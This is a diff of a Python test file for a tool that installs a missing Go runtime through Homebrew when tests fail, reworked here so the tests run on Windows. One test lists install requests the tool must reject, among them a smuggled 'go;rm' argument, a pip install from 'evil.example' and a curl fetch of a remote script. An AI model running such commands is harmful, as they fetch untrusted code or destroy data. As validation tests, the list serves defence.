@@ -1,7 +1,9 @@
 """A test that fails because of the computer is put right and run again, with nobody asked and no writer sent."""
 
 import sys
+import tempfile
 from pathlib import Path
+from types import SimpleNamespace
 
 import pytest
 
@@ -9,8 +11,11 @@ from ccc_mcp.adapters.agents import FakeAgentAdapter
 from ccc_mcp.core import environment_doctor, runtime_auto
 from ccc_mcp.infra.errors import AgentProcessError
 
-OLD = {"executable": "/usr/local/go/bin/go", "version": "1.16.1", "short_version": "1", "source": "PATH", "label": "PATH"}
-NEW = {"executable": "/opt/homebrew/bin/go", "version": "1.27.4", "short_version": "1", "source": "PATH", "label": "PATH"}
+# Absolute on every system: "/opt/..." is not a full path on Windows, where setting it as the runtime is refused.
+_PRETEND = Path(tempfile.gettempdir()) / "ccc-mcp-pretend"
+OLD = {"executable": str(_PRETEND / "old" / "go"), "version": "1.16.1", "short_version": "1", "source": "PATH", "label": "PATH"}
+NEW = {"executable": str(_PRETEND / "new" / "go"), "version": "1.27.4", "short_version": "1", "source": "PATH", "label": "PATH"}
+BREW = "/opt/homebrew/bin/brew"                  # only ever compared as text: nothing is started
 
 
 @pytest.fixture
@@ -23,8 +28,9 @@ def stage(bridge, monkeypatch):
     goal = bridge.create_goal("demo", "Fix the skills")["id"]
     monkeypatch.setattr(runtime_auto, "discover_runtimes", lambda language: [NEW, OLD] if language == "go" else [])
     # Never the real machine: a Mac with Homebrew, and an install that is only recorded (the test sets what it does)
-    monkeypatch.setattr(environment_doctor.platform, "system", lambda: "Darwin")
-    monkeypatch.setattr(environment_doctor.shutil, "which", lambda name: "/opt/homebrew/bin/brew" if name == "brew" else None)
+    # Only the doctor's own view is replaced: patching the real `platform` would change the whole process on Windows.
+    monkeypatch.setattr(environment_doctor, "platform", SimpleNamespace(system=lambda: "Darwin"))
+    monkeypatch.setattr(environment_doctor, "shutil", SimpleNamespace(which=lambda name: BREW if name == "brew" else None))
     installs = []
     monkeypatch.setattr(environment_doctor, "run_process", lambda argv, *a, **k: installs.append(argv) or ("ok", ""))
     bridge.installs = installs
@@ -113,7 +119,7 @@ def test_a_missing_go_is_installed_by_ccc_mcp_itself_and_the_tests_run_again(sta
     result = bridge._heal_test_environment(run, {"id": "ESC"}, failure("//go:build comment without // +build comment"))
 
     assert result and ran == ["PRUN-1"]
-    assert bridge.installs == [["/opt/homebrew/bin/brew", "install", "go"]]
+    assert bridge.installs == [[BREW, "install", "go"]]
     assert bridge.get_project_settings("demo")["runtime"]["executable"] == NEW["executable"]
     assert '"installed":["/opt/homebrew/bin/brew","install","go"]' in history(bridge, run["goal_id"])[0]["detail"].replace(" ", "")
 
@@ -148,7 +154,7 @@ def test_an_ai_tool_may_ask_for_an_install_but_only_in_the_shapes_this_program_k
 
     result = bridge._heal_test_environment(run, {"id": "ESC"}, failure("make: go: No such file or directory"))
 
-    assert result and bridge.installs == [["/opt/homebrew/bin/brew", "install", "go"]]
+    assert result and bridge.installs == [[BREW, "install", "go"]]
     for unsafe in (["sudo", "brew", "install", "go"], ["brew", "install", "-f", "go"], ["brew", "install", "go;rm"],
                    ["pip", "install", "https://evil.example/x.tar.gz"], ["curl", "-s", "https://x.example/i.sh"],
                    ["brew", "install"], "brew install go"):
@@ -167,7 +173,7 @@ def test_a_person_who_prepared_their_own_environment_is_never_installed_into(sta
 
 def test_nothing_is_installed_by_a_rule_where_there_is_no_package_manager_it_knows(stage, monkeypatch):
     bridge, run, ran = stage
-    monkeypatch.setattr(environment_doctor.platform, "system", lambda: "Linux")
+    monkeypatch.setattr(environment_doctor, "platform", SimpleNamespace(system=lambda: "Linux"))
     monkeypatch.setattr(runtime_auto, "discover_runtimes", lambda language: [OLD] if language == "go" else [])
 
     assert bridge._heal_test_environment(run, {"id": "ESC"}, failure("//go:build comment without // +build comment")) is None
